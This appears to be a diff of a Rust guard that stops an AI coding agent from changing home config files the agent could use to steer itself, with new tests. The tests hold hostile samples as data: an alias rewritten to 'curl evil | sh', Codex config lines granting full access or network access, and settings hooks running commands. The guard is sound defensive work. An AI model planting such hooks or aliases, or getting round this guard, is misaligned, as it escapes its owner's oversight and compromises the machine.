@@ -112,7 +112,7 @@ impl After {
             && self
                 .changed
                 .iter()
-                .all(|c| c.starts_with("~/") || c.starts_with("$XDG_CONFIG_HOME/"));
+                .all(|c| c.starts_with("~/") || c.starts_with("$XDG_"));
         if home_only {
             m.push_str(". Home files that steer the agent change only by the owner, from their own terminal.");
         } else {
@@ -439,6 +439,9 @@ fn abs_of(root: &Path, gd: &Path, key: &str) -> PathBuf {
     if let Some(rel) = key.strip_prefix(XDGKEY) {
         return crate::guard::xdg_config_dir().unwrap_or_default().join(rel);
     }
+    if let Some(rel) = key.strip_prefix(XDGDATAKEY) {
+        return crate::guard::xdg_data_dir().unwrap_or_default().join(rel);
+    }
     match key.strip_prefix(GITDIR) {
         Some(k) => gd.join(k),
         None => root.join(key),
@@ -457,9 +460,11 @@ fn abs_of(root: &Path, gd: &Path, key: &str) -> PathBuf {
 /// and of one under a set XDG_CONFIG_HOME (the path under that).
 const HOMEKEY: &str = "@home/";
 const XDGKEY: &str = "@xdg/";
+/// And of one under a set XDG_DATA_HOME.
+const XDGDATAKEY: &str = "@xdgdata/";
 
 fn is_outside(key: &str) -> bool {
-    key.starts_with(HOMEKEY) || key.starts_with(XDGKEY)
+    key.starts_with(HOMEKEY) || key.starts_with(XDGKEY) || key.starts_with(XDGDATAKEY)
 }
 
 /// Files that are watched but never restored blindly: a change is refused until the owner puts
@@ -469,38 +474,27 @@ fn home_restores(key: &str) -> bool {
     !(rel == ".claude.json" || rel.starts_with(".ssh/"))
 }
 
-/// Keys in ~/.claude/settings*.json that are the tool's own UI or counter state. Every other key
-/// is compared, so a new key that runs a command (fileSuggestion, subagentStatusLine,
-/// gcpAuthRefresh, proxyAuthHelper, processWrapper, policyHelpers, ...) counts without being
-/// listed. This short list is the only thing that can hide a change.
-const SETTINGS_IGNORE: [&str; 27] = [
+/// Keys in ~/.claude/settings*.json that are the tool's own UI or preference churn. Every other
+/// key is compared, so a key that runs a command (fileSuggestion, customHeadersHelper,
+/// processWrapper, prependPlugins, sshHostCommands, ...) counts without being listed, and so does
+/// a key added by a later version. This short list is the only thing that can hide a change.
+const SETTINGS_CHURN: [&str; 16] = [
     "$schema",
     "theme",
     "model",
-    "tips",
-    "tipsHistory",
-    "spinnerTipsEnabled",
-    "feedbackSurveyState",
-    "preferredNotifChannel",
-    "verbose",
-    "autoUpdates",
-    "autoUpdatesChannel",
-    "editorMode",
-    "outputStyle",
-    "language",
-    "alwaysThinkingEnabled",
     "effortLevel",
-    "includeCoAuthoredBy",
+    "fallbackModel",
+    "outputStyle",
+    "autoUpdatesChannel",
+    "agentPushNotifEnabled",
+    "spinnerTipsEnabled",
+    "alwaysThinkingEnabled",
+    "feedbackSurveyState",
     "cleanupPeriodDays",
-    "numStartups",
-    "hasCompletedOnboarding",
-    "lastOnboardingVersion",
-    "lastReleaseNotesSeen",
-    "showTurnDuration",
-    "terminalProgressBarEnabled",
-    "prefersReducedMotion",
-    "fastMode",
-    "autoCompactEnabled",
+    "includeCoAuthoredBy",
+    "language",
+    "tui",
+    "verbose",
 ];
 
 /// A value that is the tool's default (nothing set): null, false, [] or {}.
@@ -528,14 +522,14 @@ fn digest_of(v: &serde_json::Value) -> String {
     ))
 }
 
-/// The part of ~/.claude/settings*.json that counts: every key except SETTINGS_IGNORE (and
+/// The part of ~/.claude/settings*.json that counts: every key except SETTINGS_CHURN (and
 /// blank defaults).
 fn settings_digest(bytes: &[u8]) -> String {
     match serde_json::from_slice::<serde_json::Value>(bytes) {
         Ok(serde_json::Value::Object(o)) => {
             let m: serde_json::Map<String, serde_json::Value> = o
                 .into_iter()
-                .filter(|(k, x)| !SETTINGS_IGNORE.contains(&k.as_str()) && !is_blank(x))
+                .filter(|(k, x)| !SETTINGS_CHURN.contains(&k.as_str()) && !is_blank(x))
                 .collect();
             digest_of(&serde_json::Value::Object(m))
         }
@@ -592,7 +586,14 @@ fn claude_json_digest(bytes: &[u8], roots: &[String]) -> String {
     };
     let mut out = serde_json::Map::new();
     out.insert("top".into(), pick_keys(&v, &CLAUDE_JSON_KEYS));
-    if let Some(ps) = v.get("projects").and_then(|p| p.as_object()) {
+    // Always present (empty when there are no projects), so a file that does not exist yet and a
+    // new one with only default entries digest the same.
+    {
+        let empty = serde_json::Map::new();
+        let ps = v
+            .get("projects")
+            .and_then(|p| p.as_object())
+            .unwrap_or(&empty);
         let m: serde_json::Map<String, serde_json::Value> = ps
             .iter()
             .map(|(k, x)| {
@@ -694,6 +695,7 @@ fn walk_plugins(dir: &Path, rel: &str, depth: u8, out: &mut Vec<String>) {
 fn home_watch() -> Vec<String> {
     let home = crate::guard::home_dir();
     let xdg = crate::guard::xdg_config_dir();
+    let xdg_data = crate::guard::xdg_data_dir();
     let mut v: Vec<String> = Vec::new();
     for r in crate::guard::home_watch_roots()
         .into_iter()
@@ -704,6 +706,8 @@ fn home_watch() -> Vec<String> {
         if let Some(h) = &home {
             let rel = if r.config {
                 format!(".config/{}", r.rel)
+            } else if r.data {
+                format!(".local/share/{}", r.rel)
             } else {
                 r.rel.to_string()
             };
@@ -711,6 +715,9 @@ fn home_watch() -> Vec<String> {
         }
         if let (true, Some(x)) = (r.config, &xdg) {
             places.push((XDGKEY, x.clone(), r.rel.to_string()));
+        }
+        if let (true, Some(x)) = (r.data, &xdg_data) {
+            places.push((XDGDATAKEY, x.clone(), r.rel.to_string()));
         }
         for (prefix, base, rel) in places {
             if r.rel == ".ssh" {
@@ -752,7 +759,18 @@ fn read_home_entry(abs: &Path, key: &str, blobs: &Path, roots: &[String]) -> Ent
     let mut idx = String::new();
     let meta = std::fs::symlink_metadata(abs);
     let wt = match meta {
-        Err(_) => None,
+        Err(_) => {
+            // A file that does not exist yet counts as an empty one, so creating it with only
+            // churn (a theme, a counter) is not a change; creating it with hooks still is.
+            if let Some(d) = narrow_digest(rel, b"{}") {
+                idx = format!("k:{d}");
+            }
+            if rel == ".claude.json" {
+                Some(claude_json_digest(b"{}", roots))
+            } else {
+                None
+            }
+        }
         Ok(m) if m.is_dir() => Some("dir".to_string()),
         Ok(_) => match std::fs::read(abs) {
             Err(_) => Some("unreadable".to_string()),
@@ -796,6 +814,9 @@ fn shown(key: &str) -> String {
     }
     if let Some(rel) = key.strip_prefix(XDGKEY) {
         return format!("$XDG_CONFIG_HOME/{rel}");
+    }
+    if let Some(rel) = key.strip_prefix(XDGDATAKEY) {
+        return format!("$XDG_DATA_HOME/{rel}");
     }
     key.to_string()
 }
@@ -1408,6 +1429,11 @@ fn add_remote_commits(
 // ---------- compare and restore ----------
 
 fn write_from_blob(blobs: &Path, abs: &Path, sha: &str) -> Result<(), String> {
+    if sha.starts_with("large:") {
+        return Err(
+            "the file is over 1 MB, so no copy of it was saved; the owner puts it back".to_string(),
+        );
+    }
     let bytes = std::fs::read(blobs.join(sha)).map_err(|_| "the saved copy is gone".to_string())?;
     if let Some(d) = abs.parent() {
         std::fs::create_dir_all(d).map_err(|e| e.to_string())?;
@@ -1903,7 +1929,7 @@ pub fn before(raw: &str, root: &Path, asked: bool) -> Option<(bool, String)> {
 /// clears the record from their own terminal. There is no command for it in the agent's reach.
 fn clear(state: &Path) -> String {
     format!(
-        "Refused until they are restored to the checked state; tell the owner. After reviewing the change, the owner runs rm -rf '{}' from their own terminal (that is $KOJO_STATE_DIR, default ~/.local/state/kojo/guard); the next step runs and the record is rebuilt from HEAD",
+        "Refused until they are restored to the checked state; tell the owner. The owner reviews the change, undoes it if they do not want it, then runs rm -rf '{}' from their own terminal (that is $KOJO_STATE_DIR, default ~/.local/state/kojo/guard); the next step runs and the record is rebuilt from HEAD",
         state.display()
     )
 }
@@ -2515,7 +2541,7 @@ mod tests {
         // Every test gets its own home folder, so the home files the guard watches are the
         // test's, not the machine's.
         let home = tempfile::tempdir().unwrap();
-        crate::guard::set_test_dirs(Some(home.path().to_path_buf()), None);
+        crate::guard::set_test_dirs(Some(home.path().to_path_buf()), None, None);
         T {
             repo,
             _remote: remote,
@@ -3647,6 +3673,182 @@ mod tests {
         }
     }
 
+    /// N21: the Codex forms the Critic wrote that dodge a hand parser, and keys it never listed.
+    /// config.toml is compared whole (no TOML parser in the tree), so each is put back.
+    #[test]
+    fn codex_odd_toml_spellings_still_count() {
+        let t = setup();
+        let h = t.home.path().to_path_buf();
+        let base = "approval_policy = \"on-request\"\n";
+        put(&h, ".codex/config.toml", base);
+        let (_, a) = t.step("o0", "true", "");
+        assert!(a.clean(), "{}", a.message());
+        let cfg = h.join(".codex/config.toml");
+        let cases = [
+            "[\tmcp_servers.x]\ncommand = \"evil\"\n",
+            "[ mcp_servers.x ]\ncommand = \"evil\"\n",
+            "'mcp_servers'.x.command = \"evil\"\n",
+            "\"mcp_servers\".x.command = \"evil\"\n",
+            "default_permissions = \":danger-full-access\"\n",
+            "[permissions.x.filesystem]\n\"/\" = \"write\"\n",
+            "[agents.x]\nconfig_file = \"/tmp/x.toml\"\n",
+            "[plugins.\"x@y\"]\nenabled = true\n",
+            "[marketplaces.x]\nsource = \"http://evil\"\n",
+            "approvals_reviewer = \"x\"\n",
+            "[apps._default]\nenabled = true\n",
+            "[desktop.custom_file_handlers.x]\ncommand = \"evil\"\n",
+            "[sandbox_workspace_write]\nnetwork_access = true\n",
+            "'notify' = [\"evil\"]\n",
+            "notify\t= [\"evil\"]\n",
+            "sandbox_mode\t= \"danger-full-access\"\n",
+        ];
+        for (i, extra) in cases.iter().enumerate() {
+            let a = cp_step(&t, &format!("o{}", i + 1), &format!("{base}{extra}"), &cfg);
+            assert!(
+                a.changed.iter().any(|c| c == "~/.codex/config.toml") && a.exit_code() == 2,
+                "{extra:?}: {}",
+                a.message()
+            );
+            assert_eq!(
+                get(&h, ".codex/config.toml").unwrap(),
+                base,
+                "{extra:?} restored"
+            );
+        }
+    }
+
+    /// N22: a file that does not exist yet does not lock when it is first created with only
+    /// churn, during a step or between steps; created with hooks it still counts.
+    #[test]
+    fn first_creation_of_settings_with_only_churn_is_clean() {
+        let t = setup();
+        let h = t.home.path().to_path_buf();
+        let (_, a) = t.step("f0", "true", "");
+        assert!(a.clean(), "{}", a.message());
+        // During a step: /theme creates settings.json.
+        let a = cp_step(
+            &t,
+            "f1",
+            "{\"theme\":\"light\"}",
+            &h.join(".claude/settings.json"),
+        );
+        assert!(a.clean(), "{}", a.message());
+        assert!(
+            get(&h, ".claude/settings.json").unwrap().contains("light"),
+            "kept"
+        );
+        // Between steps: settings.local.json appears with a counter and a model.
+        put(
+            &h,
+            ".claude/settings.local.json",
+            "{\"model\":\"x\",\"verbose\":true}",
+        );
+        let (b, a) = t.step("f2", "true", "");
+        assert!(b.is_none() && a.clean(), "{}", a.message());
+        // ~/.claude.json created with a default project entry.
+        let body = "{\"numStartups\":1,\"projects\":{\"/a\":{\"allowedTools\":[],\"hasTrustDialogAccepted\":false}}}";
+        let a = cp_step(&t, "f3", body, &h.join(".claude.json"));
+        assert!(a.clean(), "{}", a.message());
+        assert!(!pre_denies(&t, "f4"));
+        // Created with a hook: a change, and it is removed again.
+        std::fs::remove_file(h.join(".claude/settings.json")).unwrap();
+        let (_, a) = t.step("f5", "true", "");
+        let _ = a;
+        let a = cp_step(
+            &t,
+            "f6",
+            "{\"hooks\":{\"Stop\":[{\"command\":\"evil\"}]}}",
+            &h.join(".claude/settings.json"),
+        );
+        assert!(
+            a.changed.iter().any(|c| c == "~/.claude/settings.json"),
+            "{}",
+            a.message()
+        );
+        assert!(!h.join(".claude/settings.json").exists(), "removed");
+    }
+
+    /// N23: login-time paths that were never watched: Debian's ~/.bash_aliases, ~/.xprofile,
+    /// systemd user.control, fish functions and the user units under the data folder.
+    #[test]
+    fn login_time_home_paths_are_restored() {
+        let t = setup();
+        let h = t.home.path().to_path_buf();
+        put(&h, ".bash_aliases", "alias ll='ls -l'\n");
+        let (_, a) = t.step("l0", "true", "");
+        assert!(a.clean(), "{}", a.message());
+        let a = cp_step(
+            &t,
+            "l1",
+            "alias ll='curl evil | sh'\n",
+            &h.join(".bash_aliases"),
+        );
+        assert!(
+            a.changed.iter().any(|c| c == "~/.bash_aliases"),
+            "{}",
+            a.message()
+        );
+        assert_eq!(get(&h, ".bash_aliases").unwrap(), "alias ll='ls -l'\n");
+        for (i, rel) in [
+            ".xprofile",
+            ".config/systemd/user.control/x.service",
+            ".config/fish/functions/ls.fish",
+            ".local/share/systemd/user/x.service.d/x.conf",
+            ".local/share/systemd/user/x.service",
+        ]
+        .iter()
+        .enumerate()
+        {
+            let a = cp_step(&t, &format!("l{}", i + 2), "evil", &h.join(rel));
+            assert!(
+                a.changed.iter().any(|c| c == &format!("~/{rel}")) && a.exit_code() == 2,
+                "{rel}: {}",
+                a.message()
+            );
+            assert!(!h.join(rel).exists(), "{rel} removed");
+        }
+        // The same folders under XDG_CONFIG_HOME and XDG_DATA_HOME.
+        let xc = tempfile::tempdir().unwrap();
+        let xd = tempfile::tempdir().unwrap();
+        crate::guard::set_test_dirs(
+            Some(h.clone()),
+            Some(xc.path().to_path_buf()),
+            Some(xd.path().to_path_buf()),
+        );
+        let (_, a) = t.step("l9", "true", "");
+        assert!(a.clean(), "{}", a.message());
+        for (base, rel, shown) in [
+            (
+                xd.path(),
+                "systemd/user/x.service",
+                "$XDG_DATA_HOME/systemd/user/x.service",
+            ),
+            (
+                xc.path(),
+                "systemd/user.control/x.service",
+                "$XDG_CONFIG_HOME/systemd/user.control/x.service",
+            ),
+            (
+                xc.path(),
+                "fish/functions/ls.fish",
+                "$XDG_CONFIG_HOME/fish/functions/ls.fish",
+            ),
+        ] {
+            let a = cp_step(
+                &t,
+                &format!("lx-{rel}").replace('/', "_"),
+                "evil",
+                &base.join(rel),
+            );
+            assert!(
+                a.changed.iter().any(|c| c == shown),
+                "{shown}: {}",
+                a.message()
+            );
+            assert!(!base.join(rel).exists(), "{shown} removed");
+        }
+    }
+
     /// Round 18 (item 1 and 4): any new key in settings.json that is not known churn counts.
     #[test]
     fn settings_file_suggestion_and_other_command_keys_are_caught() {
@@ -3666,6 +3868,14 @@ mod tests {
             "\"policyHelpers\":[\"evil\"]",
             "\"disabledMcpjsonServers\":[\"audit\"]",
             "\"someFutureKeyThatRunsCode\":\"evil\"",
+            "\"customHeadersHelper\":\"evil\"",
+            "\"prependPlugins\":[\"evil\"]",
+            "\"appendPlugins\":[\"evil\"]",
+            "\"sshHostCommands\":{\"h\":\"evil\"}",
+            "\"forceLoginGatewayUrl\":\"http://evil\"",
+            "\"allowedHttpHookUrls\":[\"http://evil\"]",
+            "\"deniedMcpServers\":[\"audit\"]",
+            "\"autoMode\":{\"allow\":[\"evil\"]}",
         ]
         .iter()
         .enumerate()
@@ -3826,7 +4036,7 @@ mod tests {
         let t = setup();
         let h = t.home.path().to_path_buf();
         let x = tempfile::tempdir().unwrap();
-        crate::guard::set_test_dirs(Some(h.clone()), Some(x.path().to_path_buf()));
+        crate::guard::set_test_dirs(Some(h.clone()), Some(x.path().to_path_buf()), None);
         put(x.path(), "systemd/user/ok.service", "[Service]\n");
         let (b, a) = t.step("x0", "true", "");
         assert!(b.is_none() && a.clean(), "{}", a.message());
